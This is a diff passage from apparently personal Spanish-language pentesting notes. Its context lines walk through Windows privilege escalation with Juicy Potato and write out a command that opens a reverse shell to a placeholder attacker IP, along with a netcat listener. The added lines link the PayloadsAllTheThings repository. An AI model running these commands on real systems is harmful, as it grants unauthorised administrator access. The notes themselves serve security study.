@@ -483,3 +483,7 @@ una vez el jucity potato se descarga, se ejecuta para intentar escalar privilegi
 .\JP.exe -t * -l <port> -p C:\Windows\System32\cmd.exe -a "/c C:\Windows\Temp\Privesc\JP.exe -e cmd <tu ip> <puerto de escucha>"
 Usuario: nc -nlvp <puerto de escucha>
 esto hace que se ejecuten comandos como administrador
+
+## PayloadsAllTheThings — nota cruda
+
+hola en este repo hay cosas que nos ayuden https://github.com/swisskyrepo/payloadsallthethings , agregalo a notas de ciberseguridad
